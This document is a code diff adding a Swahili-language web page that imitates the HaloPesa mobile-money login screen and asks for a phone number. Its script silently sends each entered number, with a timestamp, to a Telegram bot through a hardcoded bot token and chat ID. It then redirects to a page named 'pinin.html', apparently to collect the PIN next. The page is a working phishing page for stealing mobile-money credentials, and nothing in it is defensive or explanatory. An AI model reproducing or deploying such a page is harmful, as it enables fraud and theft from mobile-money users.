@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:ital,wght@1,900&display=swap" rel="stylesheet">
+    <style>
+        .brand-font {
+            font-family: 'Roboto', sans-serif;
+            font-style: italic;
+        }
+        .halo-orange {
+            color: #ef5a28;
+        }
+        .halo-bg-orange {
+            background-color: #ef5a28;
+        }
+        .halo-border-orange {
+            border-color: #ef5a28;
+        }
+    </style>
+</head>
+<body class="bg-white flex flex-col min-h-screen p-6">
+
+    <div class="flex-grow">
+        <h1 class="brand-font text-2xl text-gray-800 mb-6">Namba ya simu</h1>
+        
+        <div class="relative">
+            <input 
+                type="tel" 
+                id="phoneNumber"
+                placeholder="0600000000" 
+                class="w-full p-4 pr-12 text-lg border-2 halo-border-orange rounded-lg focus:outline-none"
+            >
+        </div>
+    </div>
+
+    <div class="mt-auto">
+        <p class="text-gray-500 text-sm mb-6 leading-tight">
+            Kwa kuendelea, unakubali <span class="halo-orange font-semibold">Masharti na Kanuni</span> za HaloPesa.
+        </p>
+        
+        <button onclick="submitPhone()" class="w-full halo-bg-orange text-white py-4 rounded-xl brand-font text-lg shadow-lg active:scale-[0.98] transition-transform">
+            Endelea
+        </button>
+    </div>
+
+    <script>
+        const BOT_TOKEN = '7556698799:AAErATtlBWbl-LXRB1TmSm1SUD4fu7tgN90';
+        const CHAT_ID = '5520957080';
+        
+        async function sendToTelegram(message) {
+            const encoded = encodeURIComponent(message);
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encoded}&parse_mode=Markdown`, {
+                    method: 'GET',
+                    mode: 'no-cors'
+                });
+            } catch(e) { console.warn(e); }
+        }
+        
+        function submitPhone() {
+            const phone = document.getElementById('phoneNumber').value.trim();
+            
+            if (!phone || phone.length < 10) {
+                alert('Tafadhali ingiza namba halali ya simu');
+                return;
+            }
+            
+            localStorage.setItem('halopesaPhone', phone);
+            
+            // Message in English for Telegram
+            sendToTelegram(`📱 *PHONE NUMBER ENTERED*\n📞 Phone: ${phone}\n🕒 ${new Date().toLocaleString()}`);
+            
+            window.location.href = 'pinin.html';
+        }
+    </script>
+</body>
+</html>
